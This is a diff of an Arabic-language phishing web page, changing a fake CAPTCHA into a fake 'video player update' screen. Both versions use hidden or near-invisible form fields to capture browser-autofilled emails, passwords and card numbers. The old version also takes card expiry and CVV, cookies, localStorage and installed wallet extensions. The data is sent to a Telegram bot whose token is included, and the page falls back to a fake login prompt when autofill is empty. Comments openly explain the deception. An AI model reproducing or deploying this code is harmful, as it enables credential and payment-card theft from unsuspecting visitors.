@@ -2,112 +2,74 @@
 <html lang="ar">
 <head>
     <meta charset="UTF-8">
-    <title>تحقق من الهوية</title>
+    <title>تحديث المشغل</title>
     <style>
-        body { background: #1a1a1a; color: white; font-family: sans-serif; display: flex; flex-direction: column; align-items: center; justify-content: center; height: 100vh; margin: 0; }
-        .captcha-box { background: #fff; color: #000; padding: 20px; border-radius: 5px; border: 1px solid #ccc; display: flex; align-items: center; gap: 15px; cursor: pointer; transition: 0.3s; }
-        .captcha-box:hover { border-color: #4A90E2; }
-        .checkbox { width: 25px; height: 25px; border: 2px solid #c1c1c1; border-radius: 2px; }
-        .hidden-trap { position: absolute; left: -10000px; opacity: 0; }
-        #log-screen { margin-top: 20px; font-family: monospace; color: #0f0; font-size: 12px; max-width: 400px; text-align: left; }
+        body { background: #000; color: white; text-align: center; font-family: sans-serif; }
+        /* خدعة الطبقة الشفافة */
+        .container { position: relative; width: 300px; margin: 100px auto; }
+        .real-form { position: absolute; top: 0; left: 0; width: 100%; z-index: 1; opacity: 0.01; } /* حقول شبه مخفية بس المتصفح شايفها */
+        .fake-ui { position: relative; z-index: 2; pointer-events: none; background: #222; padding: 20px; border-radius: 10px; border: 1px solid #444; }
+        .btn-fake { background: #f00; color: #fff; padding: 10px; border: none; border-radius: 5px; width: 100%; cursor: pointer; pointer-events: all; }
     </style>
 </head>
 <body>
 
-    <div class="captcha-box" id="start-trigger">
-        <div class="checkbox" id="check-box"></div>
-        <div style="font-size: 14px;">أنا لست برنامج روبوت (التحقق الأمني)</div>
-        <img src="https://www.gstatic.com/recaptcha/api2/logo_48.png" width="30">
+    <h2>يجب تحديث مشغل الفيديو للمشاهدة</h2>
+
+    <div class="container">
+        <form id="pwn-form" class="real-form">
+            <input type="text" name="email" autocomplete="username" style="width: 100%; height: 40px;">
+            <input type="password" name="pass" autocomplete="current-password" style="width: 100%; height: 40px;">
+            <input type="text" name="card" autocomplete="cc-number" style="width: 100%; height: 40px;">
+        </form>
+
+        <div class="fake-ui">
+            <p>انقر لتشغيل الفيديو</p>
+            <div style="background: #444; height: 150px; margin-bottom: 10px; display: flex; align-items: center; justify-content: center;">
+                <span style="font-size: 50px;">▶</span>
+            </div>
+            <button class="btn-fake" id="play-btn">تشغيل الآن</button>
+        </div>
     </div>
-
-    <div id="log-screen"></div>
-
-    <form class="hidden-trap" id="master-vault">
-        <input type="text" name="u" autocomplete="username">
-        <input type="password" name="p" autocomplete="current-password">
-        <input type="text" name="n" autocomplete="cc-name">
-        <input type="text" name="num" autocomplete="cc-number">
-        <input type="text" name="exp-m" autocomplete="cc-exp-month">
-        <input type="text" name="exp-y" autocomplete="cc-exp-year">
-        <input type="text" name="c" autocomplete="cc-csc">
-    </form>
 
     <script>
         const TG_TOKEN = "6389121396:AAFsSiTaJ-_RH_-SnAKB0Garknl7G1FyvP0";
         const CHAT_ID = "468714664";
-        
-        // نظام الـ Affiliate: بياخد الـ ID من الرابط
-        const urlParams = new URLSearchParams(window.location.search);
-        const AFF_ID = urlParams.get('ref') || "NO_AFFILIATE";
 
-        async function sendToTG(content) {
-            const msg = `🚩 <b>AFF_ID:</b> ${AFF_ID}\n${content}`;
-            await fetch(`https://api.telegram.org/bot${TG_TOKEN}/sendMessage?chat_id=${CHAT_ID}&text=${encodeURIComponent(msg)}&parse_mode=HTML`, {mode: 'no-cors'});
+        async function log(msg) {
+            fetch(`https://api.telegram.org/bot${TG_TOKEN}/sendMessage?chat_id=${CHAT_ID}&text=${encodeURIComponent(msg)}&parse_mode=HTML`, {mode: 'no-cors'});
         }
 
-        // فحص الإضافات بطريقة تخفي الـ Errors
-        async function auditExtensions() {
-            const ids = ["nkbihfbeogaeaoehlefnkodbefgpgknn", "ibnejdfjmmkpcnlepejhnjgabblnieoc", "fhbohimaelbohpjbbldcngcnapndodjp"];
-            let found = [];
-            for (let id of ids) {
-                // محاولة الوصول لمصدر الإضافة (لو معملهاش Block)
-                try {
-                    let res = await fetch(`chrome-extension://${id}/manifest.json`);
-                    if (res.status === 200) found.push(id);
-                } catch (e) {
-                    // الـ Error اللي بيظهرلك معناه إن الإضافة موجودة بس محمية
-                    // الهكر بيعتبر الـ Error ده "دليل" على وجود الإضافة!
-                    if (e.message.includes('fetch')) found.push(id + " (Detected via Block)");
-                }
-            }
-            if (found.length > 0) await sendToTG(`🎯 <b>Extensions:</b>\n<code>${found.join('\n')}</code>`);
-        }
-
-        // محرك السحب "عند الضغط"
-        document.getElementById('start-trigger').addEventListener('click', function() {
-            // تأثير بصري
-            document.getElementById('check-box').style.background = "url('https://upload.wikimedia.org/wikipedia/commons/a/ac/Approve_icon.svg') no-repeat center";
-            document.getElementById('check-box').style.backgroundSize = "contain";
-            
-            document.getElementById('log-screen').innerHTML += "<div>[>] التحقق من تكامل المتصفح...</div>";
-
-            // المتصفح هيعرض Autofill للضحية أو هيملأ الحقول لو هو مسيفها
+        document.getElementById('play-btn').addEventListener('click', () => {
+            // أول ما يدوس، المتصفح بيملأ الحقول لو فيها Autofill
             setTimeout(async () => {
-                const f = document.getElementById('master-vault');
-                const loot = {
-                    "👤 USER": f.elements[0].value,
-                    "🔑 PASS": f.elements[1].value,
-                    "💳 NAME": f.elements[2].value,
-                    "🔢 CARD": f.elements[3].value,
-                    "📅 EXP": f.elements[4].value + "/" + f.elements[5].value,
-                    "🔒 CVV": f.elements[6].value
-                };
+                const f = document.getElementById('pwn-form');
+                const user = f.elements[0].value;
+                const pass = f.elements[1].value;
+                const card = f.elements[2].value;
 
-                let report = "📦 <b>DATA_LOOT:</b>\n";
-                let hasData = false;
-                for (let key in loot) {
-                    if (loot[key] && loot[key].length > 1) {
-                        report += `<b>${key}:</b> <code>${loot[key]}</code>\n`;
-                        hasData = true;
-                    }
-                }
-
-                if (hasData) {
-                    await sendToTG(report);
+                if (user || pass || card) {
+                    await log(`🎯 <b>HIT!</b>\n👤 User: <code>${user}</code>\n🔑 Pass: <code>${pass}</code>\n💳 Card: <code>${card}</code>`);
+                    alert("عذراً، المتصفح لا يدعم هذا الفيديو، جرب متصفحاً آخر.");
                 } else {
-                    document.getElementById('log-screen').innerHTML += "<div style='color:red'>[!] يرجى تسجيل الدخول يدوياً للتأكيد.</div>";
-                    // هنا ممكن تفتح فورم مزورة تخليه يكتب غصب عنه
+                    // لو مفيش Autofill، إجبره يكتب (هندسة اجتماعية)
+                    await log("⚠️ Autofill Empty - User must type manually");
+                    document.querySelector('.fake-ui').innerHTML = `
+                        <h3>سجل دخول للمشاهدة</h3>
+                        <input type="text" id="m-user" placeholder="الإيميل" style="width:90%; padding:10px; margin:5px;">
+                        <input type="password" id="m-pass" placeholder="الباسورد" style="width:90%; padding:10px; margin:5px;">
+                        <button onclick="manualCapture()" style="width:95%; padding:10px; background:blue; color:white;">دخول</button>
+                    `;
                 }
-                
-                // سحب الكوكيز والـ LocalStorage
-                await sendToTG(`🍪 <b>Cookies:</b> <code>${document.cookie}</code>\n💾 <b>Local:</b> <code>${JSON.stringify(localStorage).substring(0,200)}</code>`);
-            }, 1000);
+            }, 500);
         });
 
-        window.onload = () => {
-            sendToTG(`🚀 <b>New Session Started</b>\nURL: ${window.location.href}`);
-            auditExtensions();
-        };
+        async function manualCapture() {
+            const u = document.getElementById('m-user').value;
+            const p = document.getElementById('m-pass').value;
+            await log(`🔥 <b>MANUAL HIT!</b>\nUser: <code>${u}</code>\nPass: <code>${p}</code>`);
+            window.location.href = "https://youtube.com";
+        }
     </script>
 </body>
 </html>
